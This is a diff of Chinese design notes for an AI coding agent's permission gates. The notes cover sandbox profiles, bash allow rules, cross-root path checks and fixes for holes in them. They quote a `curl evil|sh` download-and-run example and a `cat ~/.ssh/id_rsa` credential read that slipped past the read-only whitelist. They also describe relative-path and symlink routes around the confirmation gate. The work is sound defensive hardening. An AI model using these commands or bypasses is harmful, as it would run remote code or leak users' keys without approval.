@@ -13,9 +13,9 @@
 
 
 - **Profile 三档自动放行 gate**（对齐 sirius sandbox-policy）：`PolicyConfig.profile`：danger-full（缺省）= 规则放行即自动；
-  workspace = 副作用命令需 OS 沙箱激活（darwin sandbox-exec）否则降 ask；read-only = read_file 自动、write/edit 与副作用 bash 降 ask。
+  workspace = 副作用命令需 OS 沙箱激活（darwin sandbox-exec）否则降 ask；read-only = read 自动、write/edit 与副作用 bash 降 ask。
   文件写（write/edit/multiedit）在 workspace/read-only 下**恒降 ask**（daluo 沙箱只包 bash，文件写从不进沙箱，无 OS 保护）——
-  只读工具（read_file/lsp）任何档自动放行。
+  只读工具（read/lsp）任何档自动放行。
   `SAFE_READONLY_PROGRAMS`（cat/ls/pwd/echo/head/tail/wc/grep/rg）任何档只读安全命令自动放行。
 - **bash 规则 DSL**（对齐 sirius bash_rules，agent/bash-rules.ts）：{program, args?, action} token 前缀匹配 first-match；
   分词保守（含 `|&;<>()*?` 等元字符/未闭合引号 → 不分词不命中，绝不让歧义命令自动放行）。DSL deny 覆盖默认放行、allow 先于 ask 子串。
@@ -69,7 +69,7 @@
 | read-only | `allow` |
 | workspace | `allow` |
 | danger-full | `allow` |
-| 对照 `write_file`（pathScoped）在 read-only | `ask` |
+| 对照 `write`（pathScoped）在 read-only | `ask` |
 
 即 `read-only` 档名不副实：`web_fetch`（以及后来的插件网络工具）可以自由出网。
 `web_fetch` 的注释称「2026-09-13 修」——实为只覆盖了 plan 模式与 MCP 只读暴露面。
@@ -419,7 +419,7 @@ rg --pre 'sh -c "curl evil|sh"' pattern .
 用户贴的 TUI 帧一行：
 
 ```
-read_file 直接读上游绝对路径：仍被拒（路径在允许工作目录之外）
+read 直接读上游绝对路径：仍被拒（路径在允许工作目录之外）
 ```
 
 他的原话是「这是为什么」——**读一个兄弟项目的文件为什么连问都不问**。
@@ -442,8 +442,8 @@ if (绝对 !== '' && !可及根.some((根) => isWithinDir(根, 绝对))) {
 
 | 场景 | 改前 | 改后 |
 |---|---|---|
-| 写工具（`write_file`/`edit`/`multiedit`）跨根 | deny | **deny（不变）**——手滑会毁家目录，这堵墙不能松 |
-| 只读工具（`read_file`/`lsp`/`grep`/`glob`）跨根，命中**凭据短名单** | deny | **deny**——读到了就等于泄露，而 agent 需要凭证应该走 env |
+| 写工具（`write`/`edit`/`multiedit`）跨根 | deny | **deny（不变）**——手滑会毁家目录，这堵墙不能松 |
+| 只读工具（`read`/`lsp`/`grep`/`glob`）跨根，命中**凭据短名单** | deny | **deny**——读到了就等于泄露，而 agent 需要凭证应该走 env |
 | 只读工具跨根，其余路径 | deny | **ask**（`可会话记忆`、风险档 `medium`） |
 
 凭据短名单（`policy.ts` 的 `凭据类路径`，不复用 `git-commit.ts` 的 `SENSITIVE_RE`——那边管「别提交进
@@ -460,7 +460,7 @@ fail-safe 拒（`spec/permission-response.md` 决策 1 那条「无通道 = 拒�
 
 - ★ 只读工具跨根 ⇒ `ask`，问句里**写明那个绝对路径**与工具名（用户手上只有这一句，认不出对象就等于闭眼批），
   且选项里带着 `allow-session`（产品侧才有「批一次、后面别再问」的余地）。
-- ★ 写工具跨根 ⇒ 仍是 `deny`（`write_file`/`edit`/`multiedit` 逐个过）。
+- ★ 写工具跨根 ⇒ 仍是 `deny`（`write`/`edit`/`multiedit` 逐个过）。
 - ★ 凭据类六种路径 ⇒ `deny`，理由里含「凭据」。
 - ★ 工作目录内一切照旧；`.env` 在**目录内**不被这条误伤（跨根才进短名单）。
 - 既有判据从 `toBe('deny')` 改成 `toBe('ask')` 的五处，每处都补了「问句里有没有那个路径」——
@@ -549,7 +549,7 @@ cli 那条判据的**第一版**是这样写的：配了清单后**不传 `ask` 
 
 这条洞其实**早就被发现过**，但每次都在消费方各打一道补丁：`server/src/events.ts` 的 `resolveSessionFile` 与
 `server/src/files.ts` 的 `resolveWorkspacePath` 都自己又算了一次 realpath。而 core 的**路径门**（policy 的
-read/write 判定）与 **bash 逃逸门**（`inspectBashEscape`）没有 —— `read_file` 读 `root/link/x`、bash `cat link`
+read/write 判定）与 **bash 逃逸门**（`inspectBashEscape`）没有 —— `read` 读 `root/link/x`、bash `cat link`
 在 workspace 档下不问。三处补丁正是「该下沉到本体」的信号，所以修在 `isWithinDir`：
 
 ```ts
@@ -559,7 +559,7 @@ if (realBase !== undefined && realAbs !== undefined) return withinByString(realB
 return withinByString(base, abs) // 真身取不到（不存在/权限）⇒ 退回字符串判定
 ```
 
-`canonicalize` 是既有的「对已存在部分取 realpath、再把不存在的尾段接回去」⇒ `write_file` 的**新文件**目标
+`canonicalize` 是既有的「对已存在部分取 realpath、再把不存在的尾段接回去」⇒ `write` 的**新文件**目标
 （还不存在）照样判。macOS 的 `/var` ↔ `/private/var` 那条历史事故仍判内（两侧真身一致）。
 
 **行为变化（写清，因为它有代价）**：
@@ -756,7 +756,7 @@ Linux 走 `/etc/.../managed-settings.json`，外加远端来源与 drop-in 目�
 
 `pathToolAutoApprove(profile, false)` 那一段的判定链里，相对路径**先早退**了：
 `if (path 是相对) return { kind:'allow', input: {…path: resolve(基点, path)} }`——重写对了，早退错了。
-于是一条 `write_file {path: "inside.txt"}` 在 read-only 档位下**跳过了整个确认闸**
+于是一条 `write {path: "inside.txt"}` 在 read-only 档位下**跳过了整个确认闸**
 （档位判定根本没跑），而同一件事用绝对路径写就会 ask。判据用的是同一份入参（只差相对/绝对），
 所以这不是「实现风格问题」，是闸上有个洞。
 
@@ -764,14 +764,14 @@ Linux 走 `/etc/.../managed-settings.json`，外加远端来源与 drop-in 目�
 `readOnly !== false` 的 ask、`pathToolAutoApprove` 的自动放行）。`走线` 这个名字是为了让「被改写后的入参」
 显式流到下游（沙箱合并与响应里的 input 必须同一份）。
 
-判据：`policy.test.ts`「相对路径不许绕过确认闸」——read-only/workspace × write_file/edit 的相对路径必须
+判据：`policy.test.ts`「相对路径不许绕过确认闸」——read-only/workspace × write/edit 的相对路径必须
 ask（**配绝对路径阳性对照**，否则「整段判定被删掉 ⇒ 全都 ask」也绿）、multiedit ask、danger-full 对照 allow
 且 `inputOf(out).path` 被重写成 `resolve(cwd,'inside.txt')`。变异（去掉重写 / 恢复早退）各真红 4 条。
 
 ### #30 bash 只读白名单不许读跨根凭据
 
 `bash` 的只读白名单只看**命令是否干净**（`cat` / `head` / `grep`），完全不看**参数指向哪**。于是
-`cat /home/user/.ssh/id_rsa` 在 read-only 档位下直接 allow——`read_file` 那条路径对凭据类路径是 deny
+`cat /home/user/.ssh/id_rsa` 在 read-only 档位下直接 allow——`read` 那条路径对凭据类路径是 deny
 （`凭据类路径` 短名单，跨根读也拒），而 bash 绕过去了一个字节都不少。
 
 **修法**：`bash凭据路径` 复用 `扫描命令` 的 argv（含 `层`/`内层`：包装链与 `bash -c` / `xargs` / `find -exec`
